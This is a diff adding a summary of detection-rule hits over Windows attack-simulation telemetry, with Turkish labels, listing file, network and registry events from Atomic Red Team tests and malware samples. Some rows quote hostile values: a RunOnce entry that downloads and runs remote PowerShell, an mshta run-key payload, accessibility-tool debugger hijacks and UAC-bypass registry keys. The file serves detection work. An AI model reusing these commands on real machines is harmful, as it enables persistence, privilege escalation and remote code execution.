@@ -1,0 +1,360 @@
+
+File     bagimsiz kume 23 | davranis 335 | klasor 70 | file_event_win_csharp_compile_artefact [low]
+     48 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\<r>.cmdline
+      2 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\<r>\jrwomril.cmdline
+      2 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\<r>\3d44qqje.cmdline
+      2 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\<r>\se<n>kky.cmdline
+      2 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\<r>\sexp0tzw.cmdline
+
+File     bagimsiz kume 13 | davranis 390 | klasor 65 | file_event_win_powershell_drop_binary_or_script [medium]
+     48 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\public\sandcat.exe
+     47 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\public\splunkd.exe
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\misc\discovery.bat
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\labs\webinar<n>-labs.bat
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\initial_access\atomichta.hta
+
+File     bagimsiz kume 11 | davranis  27 | klasor 29 | file_event_win_startup_folder_file_write [medium]
+     19 klasor: c:\windows\system32\cmd.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\runwallpapersetup.cm
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\programdata\microsoft\windows\start menu\programs\startup\vbsstartup.vbs
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\vbsstartup.vbs
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\programdata\microsoft\windows\start menu\programs\startup\batstartup.bat
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\batstartup.bat
+
+File     bagimsiz kume  9 | davranis  17 | klasor 27 | file_event_win_susp_startup_folder_persistence [high]
+     19 klasor: c:\windows\system32\cmd.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\runwallpapersetup.cm
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\programdata\microsoft\windows\start menu\programs\startup\vbsstartup.vbs
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\vbsstartup.vbs
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\programdata\microsoft\windows\start menu\programs\startup\batstartup.bat
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\batstartup.bat
+
+File     bagimsiz kume  7 | davranis  34 | klasor 41 | file_event_win_powershell_exploit_scripts [high]
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\atomics\t<n>.<n>\src\get-keystrokes.ps1
+      6 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-master\atomics\t<n>.<n>\src\get-keystrokes.ps1
+      5 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-new_atomic_t<n>_<n>\atomics\t<n>.<n>\src\get-keystrokes.ps
+      1 klasor: c:\program files\7-zip\7zg.exe | c:\users\<u>\downloads\powersploit-master\recon\powerview.ps1
+      1 klasor: c:\program files\7-zip\7zg.exe | c:\users\<u>\downloads\powersploit-master\recon\invoke-reversednslookup.ps1
+
+File     bagimsiz kume  6 | davranis  11 | klasor 53 | file_event_win_susp_public_folder_extension [high]
+     48 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\public\sandcat.exe
+     47 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\public\splunkd.exe
+      1 klasor: c:\users\<u>\desktop\<n>fda59e7a8bf9f<n>abe8bbd<n>cb7c2aa4f.exe | c:\users\public\mtejh.exe
+      1 klasor: c:\program files\microsoft office\root\office16\excel.exe | c:\users\public\fewuhofe.exe
+      1 klasor: c:\windows\system32\curl.exe | c:\users\public\music\allthethingsx64.dll
+
+File     bagimsiz kume  5 | davranis 211 | klasor 42 | file_event_win_powershell_drop_powershell [low]
+     37 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\invoke-atomicredteam-master\private\invoke-checkprereqs.ps1
+     37 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\invoke-atomicredteam-master\private\get-targetinfo.ps1
+     37 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\invoke-atomicredteam-master\private\get-prereqexecutor.ps1
+     37 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\invoke-atomicredteam-master\private\atomicclassschema.ps1
+     37 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\invoke-atomicredteam-master\install-atomicsfolder.ps1
+
+File     bagimsiz kume  5 | davranis   7 | klasor 52 | file_event_win_shell_write_susp_directory [high]
+     48 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\public\sandcat.exe
+     47 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\public\splunkd.exe
+      1 klasor: c:\windows\system32\certutil.exe | c:\windows\temp\git_installer.exe
+      1 klasor: c:\windows\system32\cscript.exe | c:\users\public\libraries\how_to_restore_my_files.txt
+      1 klasor: c:\windows\system32\cmd.exe | c:\users\public\evil.hta
+
+File     bagimsiz kume  4 | davranis  45 | klasor 37 | file_event_win_powershell_module_creation [low]
+     34 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\documents\windowspowershell\modules\powershell-yaml\0.4.2\load-assemblies.ps1
+     34 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\documents\windowspowershell\modules\powershell-yaml\0.4.2\tests\powershell-yaml.te
+     34 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\documents\windowspowershell\modules\powershell-yaml\0.4.2\lib\netstandard1.3\yamld
+     34 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\documents\windowspowershell\modules\powershell-yaml\0.4.2\lib\net45\yamldotnet.dll
+     34 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\documents\windowspowershell\modules\powershell-yaml\0.4.2\lib\net35\yamldotnet.dll
+
+File     bagimsiz kume  4 | davranis  10 | klasor  6 | file_event_win_creation_system_file [medium]
+      3 klasor: c:\program files\7-zip\7zg.exe | c:\temp\downloads\svchost.exe
+      1 klasor: c:\windows\system32\cmd.exe | c:\svchost.exe
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\svchost.exe
+      1 klasor: c:\windows\system32\cmd.exe | c:\users\<u>\appdata\roaming\taskhostw.exe
+      1 klasor: c:\windows\system32\cmd.exe | c:\users\<u>\appdata\roaming\svchost.exe
+
+File     bagimsiz kume  4 | davranis  10 | klasor  4 | file_event_win_susp_legitimate_app_dropping_in_uncommon_location [high]
+      1 klasor: c:\windows\system32\certutil.exe | c:\windows\temp\git_installer.exe
+      1 klasor: c:\windows\system32\certutil.exe | c:\windows\system32\config\systemprofile\appdata\local\microsoft\windows\inetcache\ie\git-2.44.
+      1 klasor: c:\windows\system32\certutil.exe | c:\users\<u>\appdata\local\temp\2\anydesk.exe
+      1 klasor: c:\windows\system32\certutil.exe | c:\users\<u>\appdata\local\temp\<r>.exe
+      1 klasor: c:\windows\system32\mshta.exe | c:\users\<u>\appdata\local\microsoft\windows\inetcache\ie\4sj06grq\t<n>.<n>[1].hta
+
+File     bagimsiz kume  4 | davranis   6 | klasor 49 | file_event_win_ps_script_policy_test_creation_by_uncommon_process [medium]
+     46 klasor: c:\windows\system32\remotefxvgpudisablement.exe | c:\windows\temp\__psscriptpolicytest_<r>
+      5 klasor: c:\windows\system32\remotefxvgpudisablement.exe | c:\users\<u>\appdata\local\temp\__psscriptpolicytest_<r>
+      1 klasor: c:\windows\microsoft.net\framework64\v4.0.<n>\msbuild.exe | c:\users\<u>\appdata\local\temp\__psscriptpolicytest_<r>
+      1 klasor: c:\programdata\chocolatey\choco.exe | c:\users\<u>\appdata\local\temp\chocolatey\__psscriptpolicytest_<r>
+      1 klasor: c:\windows\system32\rundll32.exe | c:\users\<u>\appdata\local\temp\2\__psscriptpolicytest_<r>
+
+File     bagimsiz kume  4 | davranis   6 | klasor  4 | file_event_win_cscript_wscript_dropper [high]
+      1 klasor: c:\windows\system32\wscript.exe | c:\users\<u>\appdata\roaming\com.adobe.dunamis\prooformace negotiation.js
+      1 klasor: c:\windows\syswow64\wscript.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\1.vbs
+      1 klasor: c:\windows\syswow64\wscript.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\remcos.vbs
+      1 klasor: c:\windows\system32\wscript.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\docws.vbs
+      1 klasor: c:\windows\system32\wscript.exe | c:\users\<u>\appdata\roaming\microsoft\windows\start menu\programs\startup\dsgsdgsdgsdg.vbs
+
+File     bagimsiz kume  4 | davranis   5 | klasor  4 | file_event_win_iso_file_recent [medium]
+      1 klasor: c:\windows\explorer.exe | c:\users\<u>\appdata\roaming\microsoft\windows\recent\qbot_iso.iso.lnk
+      1 klasor: c:\windows\explorer.exe | c:\users\<u>\appdata\roaming\microsoft\windows\recent\feeltheburn.iso.lnk
+      1 klasor: c:\windows\explorer.exe | c:\users\<u>\appdata\roaming\microsoft\windows\recent\qbot1.iso.lnk
+      1 klasor: c:\windows\explorer.exe | c:\users\<u>\appdata\roaming\microsoft\windows\recent\notes.iso.lnk
+      1 klasor: c:\windows\explorer.exe | c:\users\<u>\appdata\roaming\microsoft\windows\recent\fotos.iso.lnk
+
+File     bagimsiz kume  3 | davranis  78 | klasor 37 | file_event_win_hktl_powerup_dllhijacking [high]
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\misc\discovery.bat
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\labs\webinar<n>-labs.bat
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\chain_reactions\chain_reaction_reac
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\chain_reactions\chain_reaction_plut
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\artifacts\chain_reactions\chain_reaction_fiss
+
+File     bagimsiz kume  3 | davranis   7 | klasor 37 | file_event_win_office_macro_files_created [low]
+     26 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-local-master\atomics\t<n>.<n>\bin\phishingattachment.xlsm
+      6 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-master\atomics\t<n>.<n>\bin\phishingattachment.xlsm
+      5 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-master\atomics\t<n>\src\t<n>-cc-macro.xlsm
+      5 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-new_atomic_t<n>_<n>\atomics\t<n>.<n>\bin\phishingattachmen
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\atomicredteam\tmp\atomic-red-team-new_atomics_t<n>\atomics\t<n>.<n>\bin\phishingattachment.x
+
+File     bagimsiz kume  3 | davranis   6 | klasor  3 | file_event_win_office_susp_file_extension [high]
+      1 klasor: c:\program files\microsoft office\root\office16\excel.exe | c:\users\public\fewuhofe.exe
+      1 klasor: c:\program files\microsoft office\root\office16\excel.exe | c:\programdata\asc.txt:script1.vbs
+      1 klasor: c:\program files\microsoft office\root\office16\winword.exe | c:\users\public\kjh4ek\ndj34h.bat
+      1 klasor: c:\program files\microsoft office\root\office16\winword.exe | c:\users\public\kjh4ek\ban3j.bat
+      1 klasor: c:\program files\microsoft office\root\office16\winword.exe | c:\users\public\hg32j.bat
+
+File     bagimsiz kume  3 | davranis   3 | klasor  3 | file_event_win_shell_write_susp_files_extensions [high]
+      1 klasor: c:\windows\system32\rundll32.exe | c:\users\<u>\appdata\local\temp\2\__psscriptpolicytest_<r>
+      1 klasor: c:\windows\system32\runtimebroker.exe | c:\users\<u>\appdata\local\packages\microsoft.oneconnect_8wekyb3d8bbwe\localstate\diagoutputdir
+      1 klasor: c:\users\<u>\appdata\local\temp\svchost.exe | c:\users\<u>\appdata\local\temp\ixp<n>.tmp\t<n>_~1.bat
+
+File     bagimsiz kume  2 | davranis  44 | klasor  2 | file_event_win_desktop_ini_created_by_uncommon_process [medium]
+      1 klasor: c:\users\<u>\appdata\local\temp\2\installutil.exe | c:\programdata\microsoft\windows\start menu places\desktop.ini
+      1 klasor: c:\users\<u>\appdata\local\temp\2\installutil.exe | c:\programdata\microsoft\windows\start menu\programs\system tools\desktop.ini
+      1 klasor: c:\users\<u>\appdata\local\temp\2\installutil.exe | c:\programdata\microsoft\windows\start menu\programs\startup\desktop.ini
+      1 klasor: c:\users\<u>\appdata\local\temp\2\installutil.exe | c:\programdata\microsoft\windows\start menu\programs\maintenance\desktop.ini
+      1 klasor: c:\users\<u>\appdata\local\temp\2\installutil.exe | c:\programdata\microsoft\windows\start menu\programs\desktop.ini
+
+File     bagimsiz kume  2 | davranis  37 | klasor  2 | file_event_win_dump_file_susp_creation [medium]
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\users\<u>\appdata\local\temp\lsass_<n>.dmp
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\amsi_tracer\-<n>_powershell.exe_<n>_<n>_11.dmp
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\amsi_tracer\-<n>_powershell.exe_<n>_<n>_10.dmp
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\amsi_tracer\-<n>_powershell.exe_<n>_<n>_9.dmp
+      1 klasor: c:\windows\system32\windowspowershell\v1.0\powershell.exe | c:\amsi_tracer\-<n>_powershell.exe_<n>_<n>_8.dmp
+
+File     bagimsiz kume  2 | davranis   5 | klasor  2 | file_event_win_susp_legitimate_app_dropping_exe [high]
+      1 klasor: c:\windows\system32\certutil.exe | c:\windows\temp\git_installer.exe
+      1 klasor: c:\windows\system32\certutil.exe | c:\windows\system32\config\systemprofile\appdata\local\microsoft\windows\inetcache\ie\git-2.44.
+      1 klasor: c:\windows\system32\certutil.exe | c:\users\<u>\appdata\local\temp\2\anydesk.exe
+      1 klasor: c:\windows\system32\certutil.exe | c:\users\<u>\appdata\local\temp\<r>.exe
+      1 klasor: c:\windows\system32\certutil.exe | c:\users\<u>\appdata\local\temp\2\t<n>_calc_decoded.exe
+
+Network  bagimsiz kume 12 | davranis  19 | klasor 59 | net_connection_win_susp_initiated_uncommon_or_suspicious_locations [high]
+     42 klasor: c:\users\public\splunkd.exe | <n> | true
+      4 klasor: c:\temp\upload_files\c2_agent.exe | <n> | true
+      3 klasor: c:\users\public\sandcat.exe | <n> | true
+      3 klasor: c:\temp\officesetup.exe | <n> | true
+      2 klasor: c:\temp\dcrat.exe | 53 | true
+
+Network  bagimsiz kume  3 | davranis   4 | klasor  3 | net_connection_win_wscript_cscript_outbound_connection [high]
+      1 klasor: c:\windows\syswow64\wscript.exe | <n> | true
+      1 klasor: c:\windows\system32\wscript.exe | <n> | true
+      1 klasor: c:\windows\system32\cscript.exe | 80 | true
+      1 klasor: c:\windows\syswow64\cscript.exe | <n> | true
+
+Network  bagimsiz kume  2 | davranis   5 | klasor  6 | net_connection_win_office_outbound_non_local_ip [medium]
+      5 klasor: c:\program files\microsoft office\root\office16\winword.exe | <n> | true
+      2 klasor: c:\program files\microsoft office\root\office16\excel.exe | 80 | true
+      2 klasor: c:\program files\microsoft office\root\office16\excel.exe | <n> | true
+      2 klasor: c:\program files\microsoft office\root\office16\winword.exe | 80 | true
+      1 klasor: c:\program files\microsoft office\root\office16\powerpnt.exe | <n> | true
+
+Network  bagimsiz kume  2 | davranis   3 | klasor  2 | net_connection_win_domain_dead_drop_resolvers [high]
+      1 klasor: c:\temp\dcrat.exe | 80 | true
+      1 klasor: c:\users\<u>\downloads\rclone-v1.55.1-windows-amd64\rclone-v1.55.1-windows-amd64\svchost.exe | <n> | true
+      1 klasor: c:\users\<u>\downloads\rclone-v1.55.1-windows-amd64\rclone-v1.55.1-windows-amd64\rclone.exe | <n> | true
+
+Network  bagimsiz kume  2 | davranis   2 | klasor  6 | net_connection_win_adws_unusual_connection [medium]
+      5 klasor: <unknown process> | <n> | true
+      1 klasor: c:\users\<u>\desktop\soaphound.exe | <n> | true
+
+Network  bagimsiz kume  2 | davranis   2 | klasor  2 | net_connection_win_susp_outbound_kerberos_connection [medium]
+      1 klasor: <unknown process> | 88 | true
+      1 klasor: c:\users\<u>\desktop\temp\certipy.exe | 88 | true
+
+Registry bagimsiz kume 41 | davranis  80 | klasor 62 | registry_set_new_application_appcompat [informational]
+      5 klasor: setvalue | c:\windows\system32\svchost.exe | hku\<sid>\software\microsoft\windows nt\currentversion\appcompatflags\compatibility assistant\s | binary data
+      4 klasor: setvalue | c:\windows\system32\svchost.exe | hku\<sid>\software\microsoft\windows nt\currentversion\appcompatflags\compatibility assistant\s | binary data
+      4 klasor: setvalue | c:\windows\system32\svchost.exe | hku\<sid>\software\microsoft\windows nt\currentversion\appcompatflags\compatibility assistant\s | binary data
+      4 klasor: setvalue | c:\windows\system32\svchost.exe | hku\<sid>\software\microsoft\windows nt\currentversion\appcompatflags\compatibility assistant\s | binary data
+      4 klasor: setvalue | c:\windows\system32\svchost.exe | hku\<sid>\software\microsoft\windows nt\currentversion\appcompatflags\compatibility assistant\s | binary data
+
+Registry bagimsiz kume  8 | davranis  13 | klasor  9 | registry_set_pua_sysinternals_execution_via_eula [low]
+      2 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\procdump64.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      2 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\procdump.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\program files\ansible\sysmon\sysmon64.exe | hku\<sid>\software\sysinternals\system monitor\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\tools\psexec64.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\notps.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+
+Registry bagimsiz kume  8 | davranis  13 | klasor  9 | registry_set_pua_sysinternals_susp_execution_via_eula [medium]
+      2 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\procdump64.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      2 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\procdump.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\program files\ansible\sysmon\sysmon64.exe | hku\<sid>\software\sysinternals\system monitor\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\tools\psexec64.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\notps.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+
+Registry bagimsiz kume  6 | davranis  21 | klasor  7 | registry_set_asep_reg_keys_modification_currentversion_nt [medium]
+      2 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\windows nt\currentversion\image file execution options\atbroker.exe\deb | c:\windows\system32\cmd.exe
+      2 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\windows nt\currentversion\image file execution options\displayswitch.ex | c:\windows\system32\cmd.exe
+      2 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\windows nt\currentversion\image file execution options\narrator.exe\deb | c:\windows\system32\cmd.exe
+      2 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\windows nt\currentversion\image file execution options\magnify.exe\debu | c:\windows\system32\cmd.exe
+      2 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\windows nt\currentversion\image file execution options\utilman.exe\debu | c:\windows\system32\cmd.exe
+
+Registry bagimsiz kume  6 | davranis  10 | klasor  6 | registry_set_asep_reg_keys_modification_currentversion [medium]
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hklm\software\microsoft\windows\currentversion\runonce\nextrun | powershell.exe "iex (new-object net.webclient).downloadstring(`"https://raw.githubusercontent.c
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hklm\software\microsoft\windows\currentversion\runonceex\<n>\depend\1 | c:\path\atomicredteam.dll
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hku\<sid>\software\microsoft\windows\currentversion\run\atomic red team | c:\path\atomicredteam.exe
+      1 klasor: setvalue | c:\windows\regedit.exe | hklm\software\microsoft\windows\currentversion\run\atomic | "mshta" "javascript:a=new activexobject("wscript.shell");a.run("calc.exe",0,true);close();"
+      1 klasor: setvalue | c:\temp\remcos.exe | hku\<sid>\software\microsoft\windows\currentversion\run\win32 | "c:\users\<u>\appdata\roaming\win32\win32.exe"
+
+Registry bagimsiz kume  4 | davranis  16 | klasor  4 | registry_event_susp_process_registry_modification [medium]
+      1 klasor: setvalue | c:\windows\syswow64\cscript.exe | hku\<sid>\software\microsoft\windows\currentversion\internet settings\5.0\cache\history\cachepr | visited:
+      1 klasor: setvalue | c:\windows\syswow64\cscript.exe | hku\<sid>\software\microsoft\windows\currentversion\internet settings\5.0\cache\cookies\cachepr | cookie:
+      1 klasor: setvalue | c:\windows\syswow64\cscript.exe | hku\<sid>\software\microsoft\windows\currentversion\internet settings\5.0\cache\content\cachepr | (empty)
+      1 klasor: setvalue | c:\windows\syswow64\cscript.exe | hku\<sid>\software\microsoft\windows\currentversion\internet settings\zonemap\autodetect | dword (0x<n>)
+      1 klasor: setvalue | c:\windows\syswow64\cscript.exe | hku\<sid>\software\microsoft\windows\currentversion\internet settings\zonemap\uncasintranet | dword (0x<n>)
+
+Registry bagimsiz kume  4 | davranis   5 | klasor  4 | registry_set_pua_sysinternals_renamed_execution_via_eula [high]
+      1 klasor: setvalue | c:\temp\notps.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\notprocdump64.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\notprocdump.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\sdel.exe | hku\<sid>\software\sysinternals\sdelete\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\users\<u>\appdata\local\temp\_vea.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+
+Registry bagimsiz kume  3 | davranis  13 | klasor  3 | registry_set_hide_function_user [medium]
+      1 klasor: setvalue | c:\temp\c.exe | hku\<sid>\software\microsoft\windows\currentversion\explorer\advanced\showinfotip | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\c.exe | hku\<sid>\software\microsoft\windows\currentversion\explorer\advanced\showcompcolor | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\c.exe | hku\s-1-5-20\software\microsoft\windows\currentversion\explorer\advanced\showinfotip | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\c.exe | hku\s-1-5-20\software\microsoft\windows\currentversion\explorer\advanced\showcompcolor | dword (0x<n>)
+      1 klasor: setvalue | c:\temp\c.exe | hku\s-1-5-19\software\microsoft\windows\currentversion\explorer\advanced\showinfotip | dword (0x<n>)
+
+Registry bagimsiz kume  3 | davranis   6 | klasor  3 | registry_event_office_trust_record_modification [medium]
+      1 klasor: setvalue | c:\program files\microsoft office\root\office16\winword.exe | hku\<sid>\software\microsoft\office\16.0\word\security\trusted documents\trustrecords\%userprof | binary data
+      1 klasor: setvalue | c:\program files\microsoft office\root\office16\excel.exe | hku\<sid>\software\microsoft\office\16.0\excel\security\trusted documents\trustrecords\file:/// | binary data
+      1 klasor: setvalue | c:\program files\microsoft office\root\office16\excel.exe | hku\<sid>\software\microsoft\office\16.0\excel\security\trusted documents\trustrecords\%userpro | binary data
+      1 klasor: setvalue | c:\program files\microsoft office\root\office16\excel.exe | hku\<sid>\software\microsoft\office\16.0\excel\security\trusted documents\trustrecords\%userpro | binary data
+      1 klasor: setvalue | c:\program files\microsoft office\root\office16\winword.exe | hku\<sid>\software\microsoft\office\16.0\word\security\trusted documents\trustrecords\%userprof | binary data
+
+Registry bagimsiz kume  3 | davranis   5 | klasor  3 | registry_set_bypass_uac_using_delegateexecute [high]
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\appx82a6gwre4fdg3bt<n>tn5ctqjf8msdd2\shell\open\command\delegateexecute | (empty)
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\launcher.systemsettings\shell\open\command\delegateexecute | (empty)
+      1 klasor: setvalue | c:\windows\system32\reg.exe | hku\<sid>\ms-settings\shell\open\command\delegateexecute | (empty)
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\ms-settings\shell\open\command\delegateexecute | (empty)
+      1 klasor: setvalue | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\folder\shell\open\command\delegateexecute | (empty)
+
+Registry bagimsiz kume  3 | davranis   4 | klasor  3 | registry_set_renamed_sysinternals_eula_accepted [high]
+      1 klasor: setvalue | c:\temp\notps.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\notprocdump64.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\atomicredteam\atomics\t<n>.<n>\bin\notprocdump.exe | hku\<sid>\software\sysinternals\procdump\eulaaccepted | dword (0x<n>)
+      1 klasor: setvalue | c:\users\<u>\appdata\local\temp\_vea.exe | hku\<sid>\software\sysinternals\psexec\eulaaccepted | dword (0x<n>)
+
+Registry bagimsiz kume  3 | davranis   3 | klasor  4 | registry_set_creation_service_susp_folder [high]
+      2 klasor: setvalue | c:\windows\system32\services.exe | hklm\system\currentcontrolset\services\wceservice\imagepath | c:\users\<u>\appdata\local\temp\<guid>.exe -s
+      1 klasor: setvalue | c:\windows\system32\services.exe | hklm\system\currentcontrolset\services\dellvuln\imagepath | \??\c:\temp\dell.sys
+      1 klasor: setvalue | c:\windows\system32\services.exe | hklm\system\currentcontrolset\services\malware-test\imagepath | c:\temp\upload_files\c2_agent.exe
+
+Registry bagimsiz kume  3 | davranis   3 | klasor  3 | registry_delete_removal_com_hijacking_registry_key [medium]
+      1 klasor: deletekey | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\appx82a6gwre4fdg3bt<n>tn5ctqjf8msdd2\shell\open\command | 
+      1 klasor: deletekey | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\exefile\shell\open\command | 
+      1 klasor: deletekey | c:\windows\system32\windowspowershell\v1.0\powershell.exe | hku\<sid>\folder\shell\open\command | 
+
+Registry bagimsiz kume  2 | davranis 1016 | klasor  2 | registry_set_change_winevt_channelaccess [high]
+      1 klasor: setvalue | c:\intel\build\lb3.exe | hklm\software\microsoft\windows\currentversion\winevt\channels\microsoft-windows-wordpad/diagno | o:bag:syd:(a;;0x1;;;sy)(a;;0x5;;;ba)(a;;0x1;;;la)
+      1 klasor: setvalue | c:\intel\build\lb3.exe | hklm\software\microsoft\windows\currentversion\winevt\channels\microsoft-windows-wordpad/debug\ | o:bag:syd:(a;;0x1;;;sy)(a;;0x5;;;ba)(a;;0x1;;;la)
+      1 klasor: setvalue | c:\intel\build\lb3.exe | hklm\software\microsoft\windows\currentversion\winevt\channels\microsoft-windows-wordpad/admin\ | o:bag:syd:(a;;0x1;;;sy)(a;;0x5;;;ba)(a;;0x1;;;la)
